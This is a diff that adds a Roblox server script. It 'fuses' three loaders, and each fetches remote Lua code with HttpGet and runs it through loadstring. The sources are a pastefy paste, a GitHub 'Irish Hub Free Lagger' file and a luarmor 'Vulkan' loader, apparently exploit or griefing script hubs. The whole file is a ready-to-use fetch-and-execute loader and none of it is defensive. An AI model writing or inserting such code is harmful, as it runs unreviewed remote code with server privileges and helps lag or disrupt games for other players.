@@ -1,0 +1,21 @@
+-- Fused Roblox Script - Combines all 3 loaders
+-- Place this as a NORMAL Script in ServerScriptService
+
+print("🚀 Starting fused script with 3 loaders...")
+
+task.spawn(function()
+    print("Loading Script 1...")
+    loadstring(game:HttpGet("https://pastefy.app/v34Tt4oq/raw"))()
+end)
+
+task.spawn(function()
+    print("Loading Script 2 (Irish Hub Free Lagger)...")
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/irishhub-scriptzzz/Irish-hub-free-lagger/refs/heads/main/Irish%20Hub%20Free%20Lagger"))()
+end)
+
+task.spawn(function()
+    print("Loading Script 3 (Vulkan)...")
+    loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/9be028df6511e5b121e5c2dfef420e02.lua"))()
+end)
+
+print("✅ All 3 scripts have been launched in parallel.")
